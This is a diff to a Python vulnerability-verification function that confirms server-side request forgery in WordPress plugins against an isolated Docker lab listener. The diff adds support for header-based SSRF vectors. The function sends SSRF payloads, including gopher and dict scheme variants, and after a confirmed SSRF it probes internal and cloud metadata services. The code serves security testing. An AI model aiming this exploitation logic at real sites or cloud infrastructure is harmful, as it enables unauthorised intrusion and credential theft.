@@ -10389,13 +10389,19 @@ def verify_wordpress_ssrf(
     shortcode_name: Optional[str] = None,
     keep_lab_on_failure: bool = False,
     url_bypass_fragment: str = "",
+    ssrf_header: str = "",
 ) -> WpVerifyResult:
     """Verifica SSRF levantando un contenedor 'callback' en la MISMA red Docker del laboratorio
     (no expuesto a internet, solo alcanzable desde dentro) y apuntando el parametro de URL/fichero
     remoto que la hipotesis cita hacia el, con un TOKEN aleatorio en la ruta. Si el endpoint
     vulnerable hace de verdad una peticion saliente, la conexion queda grabada en el log del
     listener con ese token exacto -- prueba de que el SERVIDOR (no el navegador del atacante)
-    emitio la peticion, no una deduccion por status code o por tiempo de respuesta."""
+    emitio la peticion, no una deduccion por status code o por tiempo de respuesta.
+
+    ssrf_header: si el vector SSRF va en una CABECERA HTTP (ej. x-forwarded-host) en vez de un
+    parametro del body/query, pasa el nombre de la cabecera aqui -- mismo patron que
+    verify_generic_ssrf, para que un plugin con SSRF basado en cabecera no caiga sin verificar
+    solo porque no hay url_param."""
     step = on_step or (lambda _m: None)
     pre = _check_prereqs(plugin_source_dir, slug)
     if pre is not None:
@@ -10404,12 +10410,17 @@ def verify_wordpress_ssrf(
     t0 = time.time()
 
     url_param = url_param_hint or _pick_param(parameters, _URL_HINTS)
-    if not url_param:
+    if not url_param and not ssrf_header:
         res.detail = "no se identifico el parametro que lleva la URL/recurso remoto"
         res.limitations.append("la verificacion de SSRF necesita saber que parametro lleva la "
                                "URL remota; afina 'parameters' en la hipotesis del LLM o pasalo "
-                               "a mano (url_param_hint)")
+                               "a mano (url_param_hint) o ssrf_header si el vector SSRF va en "
+                               "una cabecera HTTP")
         return res
+    if not url_param and ssrf_header:
+        # Header-based SSRF: no body/query param needed -- sentinel value, removed from the
+        # payload dict before sending (same pattern as verify_generic_ssrf).
+        url_param = "__ssrf_header__"
 
     lab = _Lab(_token())
     boot = None
@@ -10555,13 +10566,25 @@ def verify_wordpress_ssrf(
         for attempt_url in build_urls(_token()):
             token = attempt_url.rsplit("binoracle-ssrf-", 1)[-1]
             payload = dict(base_params)
-            payload[url_param] = attempt_url
-            step(f"probando {m} {endpoint} con {url_param}={attempt_url!r}...")
+            # Header-based SSRF: when ssrf_header is set, inject the callback host:port as a
+            # header value instead of a body/query param (same pattern as verify_generic_ssrf).
+            _req_headers_wp = None
+            if ssrf_header:
+                _header_val_wp = attempt_url.replace("http://", "").replace("https://", "").split("/")[0]
+                _req_headers_wp = {ssrf_header: _header_val_wp}
+                payload.pop("__ssrf_header__", None)
+                step(f"probando {m} {endpoint} con cabecera {ssrf_header}={_header_val_wp!r}...")
+            else:
+                payload[url_param] = attempt_url
+                step(f"probando {m} {endpoint} con {url_param}={attempt_url!r}...")
             entry = {"url": attempt_url, "token": token}
+            if ssrf_header:
+                entry["ssrf_header"] = ssrf_header
             try:
                 resp = boot.sub_sess.request(m, boot.base_url + endpoint,
                                    data=payload if m != "GET" else None,
-                                   params=payload if m == "GET" else None, timeout=20)
+                                   params=payload if m == "GET" else None, timeout=20,
+                                   headers=_req_headers_wp)
                 entry["status"] = resp.status_code
                 if not first_resp_captured:
                     # recorte de la respuesta PROPIA del endpoint atacado (no el log del
@@ -10580,7 +10603,8 @@ def verify_wordpress_ssrf(
                         resp_admin = boot.admin_sess.request(
                             m, boot.base_url + endpoint,
                             data=payload if m != "GET" else None,
-                            params=payload if m == "GET" else None, timeout=20)
+                            params=payload if m == "GET" else None, timeout=20,
+                            headers=_req_headers_wp)
                         entry["status_admin"] = resp_admin.status_code
                         if not first_resp_captured:
                             res.evidence["respuesta_cuerpo_recorte"] = (resp_admin.text or "")[:500]
@@ -10608,14 +10632,22 @@ def verify_wordpress_ssrf(
             step("SSRF: probando variantes extendidas (gopher://, dict://, 0.0.0.0, IPv6)...")
             for _xurl in _ssrf_url_variants(lab.listener, listener_ip, 8080, _extra_path):
                 _xpayload = dict(base_params)
-                _xpayload[url_param] = _xurl
-                step(f"SSRF extended: {m} {endpoint} {url_param}={_xurl!r}...")
+                _xheaders_wp = None
+                if ssrf_header:
+                    _xheader_val = _xurl.split("://", 1)[-1].split("/")[0]
+                    _xheaders_wp = {ssrf_header: _xheader_val}
+                    _xpayload.pop("__ssrf_header__", None)
+                    step(f"SSRF extended: {m} {endpoint} cabecera {ssrf_header}={_xheader_val!r}...")
+                else:
+                    _xpayload[url_param] = _xurl
+                    step(f"SSRF extended: {m} {endpoint} {url_param}={_xurl!r}...")
                 _xentry: dict = {"url": _xurl, "token": _extra_tok, "extended": True}
                 try:
                     _xr = boot.sub_sess.request(
                         m, boot.base_url + endpoint,
                         data=_xpayload if m != "GET" else None,
-                        params=_xpayload if m == "GET" else None, timeout=20)
+                        params=_xpayload if m == "GET" else None, timeout=20,
+                        headers=_xheaders_wp)
                     _xentry["status"] = _xr.status_code
                 except Exception as _xe:
                     _xentry["peticion_error"] = str(_xe)
@@ -10632,9 +10664,14 @@ def verify_wordpress_ssrf(
                     step(f"VERIFICADO (variante extendida): listener recibio token via {_xurl!r}")
                     break
 
+        # Vector descriptivo para evidencia/mensajes: nombre de cabecera cuando es header-based
+        # SSRF, nombre de parametro en caso contrario -- evita filtrar el sentinel interno
+        # "__ssrf_header__" a la evidencia que se le presenta al usuario.
+        _vector_label = f"cabecera {ssrf_header}" if ssrf_header else url_param
         res.evidence.update({
             "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
-            "url_param": url_param, "listener_ip": listener_ip,
+            "url_param": "(header)" if ssrf_header else url_param,
+            "ssrf_header": ssrf_header or None, "listener_ip": listener_ip,
             "metodo": m, "endpoint": endpoint, "intentos": tried,
         })
 
@@ -10645,7 +10682,7 @@ def verify_wordpress_ssrf(
             _scheme_note = (f" (bypass via scheme {_bypass_scheme!r})" if _bypass_scheme else "")
             res.detail = (f"SSRF confirmado{_scheme_note}: el listener interno (inalcanzable desde "
                           f"fuera del laboratorio) recibio una conexion con el token exacto tras la "
-                          f"peticion con {url_param}={res.evidence['callback_url_ganadora']!r} "
+                          f"peticion con {_vector_label}={res.evidence['callback_url_ganadora']!r} "
                           f"-- prueba de que el SERVIDOR emitio la peticion saliente, no el "
                           f"navegador del atacante")
             step(f"VERIFICADO: el listener interno recibio el token "
@@ -10657,13 +10694,13 @@ def verify_wordpress_ssrf(
             _capture_terminal_shot(
                 boot,
                 title="binoracle · SSRF evidence — listener log",
-                content=f"[SSRF CONFIRMED]\nServer made outbound request to internal listener.\n\nURL param: {url_param}={_callback_url!r}\nToken received: {_token_val}\n\nListener log:\n{_log_val}",
+                content=f"[SSRF CONFIRMED]\nServer made outbound request to internal listener.\n\nURL param: {_vector_label}={_callback_url!r}\nToken received: {_token_val}\n\nListener log:\n{_log_val}",
                 highlight=_token_val,
                 caption_es=(f"Paso 5 (CLAVE): SSRF CONFIRMADO — log del listener interno con "
                             f"el token exacto recibido. El servidor hizo la peticion saliente: "
-                            f"{url_param}={_callback_url!r}"),
+                            f"{_vector_label}={_callback_url!r}"),
                 caption_en=(f"Step 5 (KEY): SSRF CONFIRMED — internal listener log shows "
-                            f"token received from server-side request: {url_param}={_callback_url!r}"),
+                            f"token received from server-side request: {_vector_label}={_callback_url!r}"),
                 url=boot.base_url + endpoint)
             # --- Post-SSRF escalation: probe internal/cloud services ---
             try:
@@ -10698,11 +10735,19 @@ def verify_wordpress_ssrf(
                 _ssrf_post_hits = []
                 for _svc_name, _svc_url in _ssrf_probe_targets:
                     try:
-                        _sp = dict(base_params); _sp[url_param] = _svc_url
+                        _sp = dict(base_params)
+                        _sp_headers = None
+                        if ssrf_header:
+                            _sp_headers = {ssrf_header:
+                                           _svc_url.split("://", 1)[-1].split("/")[0]}
+                            _sp.pop("__ssrf_header__", None)
+                        else:
+                            _sp[url_param] = _svc_url
                         _sr = boot.sub_sess.request(
                             m, boot.base_url + endpoint,
                             data=_sp if m != "GET" else None,
                             params=_sp if m == "GET" else None,
+                            headers=_sp_headers,
                             timeout=6)
                         _sbody = getattr(_sr, "text", "") or ""
                         # Classify response: metadata keywords, Docker/K8s JSON, Consul/ES data
